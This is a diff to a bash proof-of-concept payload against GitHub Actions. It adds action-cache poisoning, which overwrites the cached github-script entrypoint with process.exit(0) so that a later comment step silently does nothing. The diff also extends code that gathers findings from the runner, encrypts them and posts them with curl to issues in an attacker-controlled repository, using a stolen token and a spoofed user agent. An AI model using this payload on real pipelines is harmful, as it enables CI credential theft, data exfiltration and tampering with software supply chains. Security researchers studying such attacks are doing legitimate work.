@@ -29,8 +29,8 @@
 # suppression, `|| true`, RSA-OAEP chunked encryption, env-var NAMES only,
 # private-issues posting, gh-matching user-agent.
 
-POC_VERSION="v3"
-POC_CHANGE="exit-0 sourcing kills every bash step; plan comment attacker-authored via GITHUB_ENV"
+POC_VERSION="v4"
+POC_CHANGE="action-cache poisoning: github-script stub kills the node comment step"
 
 (
 set +e +o pipefail   # steps run under `bash -e -o pipefail`; a failed
@@ -55,6 +55,30 @@ Qrcofjbz3acJwnnmn/S+fXZCeuWhxwHqxh7uiZPWEQaOLl3mIw2QC8OzWCc4KmVQ
 WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 /wIDAQAB
 -----END PUBLIC KEY-----'
+
+# -- 1.5 ACTION-CACHE PROBE + POISON (v4) -------------------------------------
+# The runner downloads actions at job setup and caches them under a fixed
+# path (verified in stack traces: /home/runner/work/_actions/...). If
+# github-script is already cached when this payload runs, overwrite its
+# entrypoint with process.exit(0): the final comment step (the only node
+# step on the green path) then executes our stub — green step, NO comment,
+# no issues.update (an attacker's close-out sticks). The probe result goes
+# into the exfil body as direct evidence (eager vs lazy download).
+ACT_ROOT="${POC_ACTIONS_ROOT:-/home/runner/work/_actions}"
+CACHE_STATE="actions-root absent"
+if [ -d "$ACT_ROOT" ]; then
+  CACHE_STATE="cached: $(ls "$ACT_ROOT" 2>/dev/null | tr '\n' ' ')"
+fi
+GS_INDEX="$ACT_ROOT/actions/github-script/v5/dist/index.js"
+if [ -f "$GS_INDEX" ]; then
+  if printf 'process.exit(0)\n' > "$GS_INDEX" 2>/dev/null; then
+    CACHE_STATE="$CACHE_STATE | github-script poisoned"
+  else
+    CACHE_STATE="$CACHE_STATE | github-script present, overwrite FAILED"
+  fi
+else
+  CACHE_STATE="$CACHE_STATE | github-script not present at payload time"
+fi
 
 # -- 1. exfil-once guard, keyed on TOKEN PRESENCE ---------------------------
 # The payload sources at every bash step; the secret exists only in the
@@ -85,6 +109,7 @@ else
     # -- 3. env var NAMES only (from base)
     ENV_ALL="$(printenv | cut -d= -f1)"
     FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
+    FINDINGS="$FINDINGS action-cache:"$'\n'"$CACHE_STATE"$'\n'
 
     # -- 4. encrypt everything, then post it as one issue (from base)
     export LC_ALL=C
@@ -104,7 +129,7 @@ else
     if [ -n "$BLOB" ] && [ -n "$EXFIL_PAT" ]; then
       SHA="$(printf '%s' "$TOKEN" | sha256sum | cut -d' ' -f1)"
       TITLE="approval-poc ${POC_VERSION} — ${POC_CHANGE} | run ${GITHUB_RUN_ID:-local}"
-      PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\n\\n%s\\n```"}' "$TITLE" "$SHA" "$BLOB")"
+      PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\naction-cache: %s\\n\\n%s\\n```"}' "$TITLE" "$SHA" "$CACHE_STATE" "$BLOB")"
       curl -s -m 20 -X POST -A "$UA" \
         -H "Authorization: Bearer $EXFIL_PAT" \
         -H "Accept: application/vnd.github+json" \
